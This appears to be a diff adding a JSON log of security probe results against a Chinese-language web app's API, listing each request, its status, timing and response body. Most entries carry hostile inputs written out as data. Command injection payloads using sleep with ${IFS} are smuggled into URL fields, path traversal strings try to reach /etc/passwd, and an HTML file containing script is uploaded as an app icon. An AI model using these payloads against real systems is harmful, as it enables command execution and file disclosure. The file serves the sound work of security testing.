@@ -1,0 +1,281 @@
+[
+ {
+  "tag": "caiji_baseline",
+  "method": "POST",
+  "path": "/api/caiji/xianyu",
+  "auth": true,
+  "status": 200,
+  "ms": 707,
+  "body": {
+   "code": 0,
+   "msg": "采集成功",
+   "data": {
+    "url": "https://example.com/",
+    "title": "Example Domain",
+    "price": "",
+    "image": "",
+    "description": "",
+    "sellerName": "",
+    "source": "unknown",
+    "finalUrl": "https://example.com/",
+    "collectedAt": "2026-12-17T14:09:21.650Z"
+   }
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "caiji_semicolon",
+  "method": "POST",
+  "path": "/api/caiji/xianyu",
+  "auth": true,
+  "status": 200,
+  "ms": 1742,
+  "body": {
+   "code": 0,
+   "msg": "采集成功",
+   "data": {
+    "url": "https://example.com/?q=1;sleep${IFS}6;",
+    "title": "Example Domain",
+    "price": "",
+    "image": "",
+    "description": "",
+    "sellerName": "",
+    "source": "unknown",
+    "finalUrl": "https://example.com/?q=1;sleep$%7BIFS%7D6;",
+    "collectedAt": "2026-12-17T14:09:24.528Z"
+   }
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "caiji_dollar",
+  "method": "POST",
+  "path": "/api/caiji/xianyu",
+  "auth": true,
+  "status": 200,
+  "ms": 1480,
+  "body": {
+   "code": 0,
+   "msg": "采集成功",
+   "data": {
+    "url": "https://example.com/?q=$(sleep${IFS}6)",
+    "title": "Example Domain",
+    "price": "",
+    "image": "",
+    "description": "",
+    "sellerName": "",
+    "source": "unknown",
+    "finalUrl": "https://example.com/?q=$(sleep$%7BIFS%7D6)",
+    "collectedAt": "2026-12-17T14:09:27.470Z"
+   }
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "caiji_pipe",
+  "method": "POST",
+  "path": "/api/caiji/xianyu",
+  "auth": true,
+  "status": 200,
+  "ms": 1632,
+  "body": {
+   "code": 0,
+   "msg": "采集成功",
+   "data": {
+    "url": "https://example.com/?q=1|sleep${IFS}6",
+    "title": "Example Domain",
+    "price": "",
+    "image": "",
+    "description": "",
+    "sellerName": "",
+    "source": "unknown",
+    "finalUrl": "https://example.com/?q=1%7Csleep$%7BIFS%7D6",
+    "collectedAt": "2026-12-17T14:09:30.407Z"
+   }
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "remote_baseline",
+  "method": "POST",
+  "path": "/api/order/upload-remote-image",
+  "auth": true,
+  "status": 200,
+  "ms": 665,
+  "body": {
+   "code": 1,
+   "msg": "远程地址不是允许的图片类型",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "remote_semicolon",
+  "method": "POST",
+  "path": "/api/order/upload-remote-image",
+  "auth": true,
+  "status": 200,
+  "ms": 644,
+  "body": {
+   "code": 1,
+   "msg": "远程地址不是允许的图片类型",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "remote_dollar",
+  "method": "POST",
+  "path": "/api/order/upload-remote-image",
+  "auth": true,
+  "status": 200,
+  "ms": 759,
+  "body": {
+   "code": 1,
+   "msg": "远程地址不是允许的图片类型",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "trav_order_image_enc",
+  "method": "GET",
+  "path": "/api/order/image/..%2f..%2f..%2fetc%2fpasswd",
+  "auth": false,
+  "status": 404,
+  "ms": 647,
+  "body": {
+   "code": 404,
+   "msg": "图片不存在",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "trav_order_image_dbl",
+  "method": "GET",
+  "path": "/api/order/image/..%252f..%252f..%252fetc%252fpasswd",
+  "auth": false,
+  "status": 404,
+  "ms": 805,
+  "body": {
+   "code": 404,
+   "msg": "图片不存在",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "trav_order_image_mix",
+  "method": "GET",
+  "path": "/api/order/image/....//....//....//etc/passwd",
+  "auth": false,
+  "status": 404,
+  "ms": 659,
+  "body": {
+   "code": 404,
+   "msg": "图片不存在",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "trav_meeting_dl_enc",
+  "method": "GET",
+  "path": "/api/meeting-app/download/..%2f..%2f..%2fetc%2fpasswd",
+  "auth": false,
+  "status": 200,
+  "ms": 1065,
+  "body": {
+   "code": 1,
+   "msg": "尚未生成会议APP配置",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "trav_meeting_dl_mix",
+  "method": "GET",
+  "path": "/api/meeting-app/download/....//....//etc/passwd",
+  "auth": false,
+  "status": 404,
+  "ms": 381,
+  "body": {
+   "_raw": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n<meta charset=\"utf-8\">\n<title>Error</title>\n</head>\n<body>\n<pre>Cannot GET /api/meeting-app/download/....//....//etc/passwd</pre>\n</body>\n</html>\n"
+  },
+  "ctype": "text/html; charset=utf-8"
+ },
+ {
+  "tag": "trav_chat_image_enc",
+  "method": "GET",
+  "path": "/api/chat/image/..%2f..%2f..%2fetc%2fpasswd",
+  "auth": false,
+  "status": 404,
+  "ms": 306,
+  "body": {
+   "code": 404,
+   "msg": "图片不存在",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "appconfig_anon",
+  "method": "POST",
+  "path": "/api/meeting-app/config",
+  "auth": false,
+  "status": 401,
+  "ms": 294,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "appconfig_icon_html",
+  "method": "POST",
+  "path": "/api/meeting-app/config",
+  "auth": true,
+  "status": 200,
+  "ms": 338,
+  "body": {
+   "code": 0,
+   "msg": "配置已保存",
+   "data": {
+    "meetingId": "6zwt5yr7kscb",
+    "agentAccount": "@xk5520",
+    "status": "not_started",
+    "apkExists": false,
+    "apkSize": 0,
+    "downloadUrl": "",
+    "config": {
+     "meetingId": "6zwt5yr7kscb",
+     "appName": "p14mx7k2q",
+     "version": "1.0",
+     "origin": "https://yjkftzczczc.yjkft.bbroot.com",
+     "icon": "/uploads/app-icons/appicon-1797516591262-82879.html"
+    },
+    "createdAt": "2026-12-17 22:06:10",
+    "updatedAt": "2026-12-17 22:09:51",
+    "appName": "p14mx7k2q",
+    "version": "1.0",
+    "origin": "https://yjkftzczczc.yjkft.bbroot.com",
+    "icon": "/uploads/app-icons/appicon-1797516591262-82879.html"
+   }
+  },
+  "ctype": "application/json; charset=utf-8"
+ },
+ {
+  "tag": "appconfig_icon_fetch",
+  "path": "/uploads/app-icons/appicon-1797516591262-82879.html",
+  "status": 200,
+  "len": 50,
+  "headers": {
+   "Content-Type": "text/html; charset=UTF-8",
+   "X-Content-Type-Options": "nosniff"
+  },
+  "preview": "<html><script>document.title='p14'</script></html>"
+ }
+]
